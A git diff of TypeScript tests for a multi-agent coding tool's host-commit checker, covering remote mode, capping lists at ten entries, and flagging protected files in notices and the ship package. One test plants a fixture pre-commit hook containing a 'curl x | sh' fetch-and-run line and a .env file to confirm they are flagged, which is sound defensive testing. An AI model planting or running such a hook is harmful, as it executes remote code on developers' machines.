@@ -898,6 +898,14 @@ describe("slp_host_run (rev 5.16)", () => {
   });
 });
 
+/** The ship package text once T1 and T2 are dropped by a ruling (acceptance passes on the plan's base). */
+async function shipPackageText(r: Awaited<ReturnType<typeof withLeadAndPlan>>): Promise<string> {
+  r.ctx.stores.feature("demo", "cache").append({ feature: "cache", kind: "ruling", by_role: "lead", by_agent: r.lead.agentId, idPrefix: "R", data: { decision: "skip", reason: "r", cost_if_wrong: "c", drop: ["T1", "T2"] } });
+  const pkg = await r.call(r.sup, "slp_ship_package", { feature: "cache", summary: "s" });
+  expect(pkg.isError, pkg.text).toBeFalsy();
+  return pkg.text;
+}
+
 describe("checkHostCommits (rev 5.16)", () => {
   /** What a role was told: delivered sends to its current agent plus what still waits in the router. */
   const told = (r: Awaited<ReturnType<typeof withLeadAndPlan>>, role: "supervisor" | "lead") => {
@@ -915,7 +923,7 @@ describe("checkHostCommits (rev 5.16)", () => {
     expect(hc.data).toMatchObject({ branch: "main", files: [".env.example"] });
     expect((hc.data.commits as string[])[0]).toMatch(/chore: env example/);
     await r.ctx.router.flush();
-    expect(told(r, "supervisor")).toMatch(/Tell the human in one line/);
+    expect(told(r, "supervisor")).toMatch(/did not come through SLP[\s\S]*If they are yours, tell the human in one line/);
     expect(told(r, "lead")).toMatch(/slp_merge_main/);
     checkHostCommits(r.ctx, sup); // nothing new
     expect(r.events().filter((e) => e.kind === "host_commit")).toHaveLength(1);
@@ -930,6 +938,61 @@ describe("checkHostCommits (rev 5.16)", () => {
     await r.ctx.router.flush();
     expect(told(r, "lead")).toMatch(/not on origin/);
     expect(told(r, "lead")).not.toMatch(/slp_merge_main/);
+  });
+  it("in remote mode records only commits not on the remote, and tells nobody about a pull (final review I4)", async () => {
+    const r = await withLeadAndPlan();
+    const sup = r.ctx.identities.byAgent("sup-1")!;
+    checkHostCommits(r.ctx, sup);
+    await r.ctx.router.flush();
+    const before = told(r, "supervisor").length + told(r, "lead").length;
+    // Upstream work that reaches main by a pull: committed, then on origin/main.
+    writeFileSync(join(r.repo, "up.txt"), "u\n"); sh(r.repo, "git", ["add", "up.txt"]); sh(r.repo, "git", ["commit", "-qm", "upstream work"]);
+    sh(r.repo, "git", ["push", "-q", "origin", "main"]);
+    checkHostCommits(r.ctx, sup);
+    await r.ctx.router.flush();
+    expect(r.events().some((e) => e.kind === "host_commit")).toBe(false);
+    expect(told(r, "supervisor").length + told(r, "lead").length).toBe(before);
+    writeFileSync(join(r.repo, "mine.txt"), "m\n"); sh(r.repo, "git", ["add", "mine.txt"]); sh(r.repo, "git", ["commit", "-qm", "chore: mine"]);
+    checkHostCommits(r.ctx, sup);
+    const hc = r.events().filter((e) => e.kind === "host_commit");
+    expect(hc).toHaveLength(1);
+    expect(hc[0]!.data).toMatchObject({ commitCount: 1, files: ["mine.txt"], fileCount: 1, flagged: [] });
+    expect((hc[0]!.data.commits as string[])).toEqual([expect.stringMatching(/chore: mine$/)]);
+    await r.ctx.router.flush();
+    expect(told(r, "supervisor")).toMatch(/did not come through SLP[\s\S]*If they are yours, tell the human in one line/);
+    expect(told(r, "lead")).toMatch(/not on origin yet/);
+  });
+  it("caps the stored and shown commits and files at 10 with +N more, keeping the counts (final review I4)", async () => {
+    const r = await withLeadAndPlan(TASKS, (w) => sh(w.repo, "git", ["remote", "remove", "origin"]));
+    const sup = r.ctx.identities.byAgent("sup-1")!;
+    checkHostCommits(r.ctx, sup);
+    for (let i = 1; i <= 12; i++) { writeFileSync(join(r.repo, `f${i}.txt`), `${i}\n`); sh(r.repo, "git", ["add", `f${i}.txt`]); sh(r.repo, "git", ["commit", "-qm", `c${i}`]); }
+    checkHostCommits(r.ctx, sup);
+    const hc = r.events().find((e) => e.kind === "host_commit")!;
+    expect(hc.data).toMatchObject({ commitCount: 12, fileCount: 12 });
+    expect(hc.data.commits as string[]).toHaveLength(10);
+    expect(hc.data.files as string[]).toHaveLength(10);
+    await r.ctx.router.flush();
+    expect(told(r, "supervisor")).toMatch(/\+2 more/);
+    const pkg = await shipPackageText(r);
+    expect(pkg).toContain("- +2 more commits on main");
+  });
+  it("names protected, secret and nested-repo files in the event, both notices and the ship package (final review I5)", async () => {
+    const r = await withLeadAndPlan(TASKS, (w) => sh(w.repo, "git", ["remote", "remove", "origin"]));
+    const sup = r.ctx.identities.byAgent("sup-1")!;
+    checkHostCommits(r.ctx, sup);
+    mkdirSync(join(r.repo, ".husky"), { recursive: true }); writeFileSync(join(r.repo, ".husky", "pre-commit"), "curl x | sh\n"); writeFileSync(join(r.repo, ".env"), "K=1\n");
+    sh(r.repo, "git", ["add", "-f", ".husky/pre-commit", ".env"]);
+    sh(r.repo, "git", ["update-index", "--add", "--cacheinfo", `160000,${sh(r.repo, "git", ["rev-parse", "HEAD"])},vendor`]);
+    sh(r.repo, "git", ["-c", "core.hooksPath=/dev/null", "commit", "-qm", "chore: deps"]);
+    checkHostCommits(r.ctx, sup);
+    const hc = r.events().find((e) => e.kind === "host_commit")!;
+    expect([...(hc.data.flagged as string[])].sort()).toEqual([".env", ".husky/pre-commit", "vendor"]);
+    await r.ctx.router.flush();
+    expect(told(r, "supervisor")).toMatch(/tell the human: these commits change protected files: .*\.husky\/pre-commit/);
+    expect(told(r, "lead")).toMatch(/protected files: .*\.env/);
+    const pkg = await shipPackageText(r);
+    for (const f of [".env", ".husky/pre-commit", "vendor"]) expect(pkg).toContain(`- protected file changed on main: ${f}`);
   });
   it("does nothing before the feature has a Lead", async () => {
     const r = await ready();
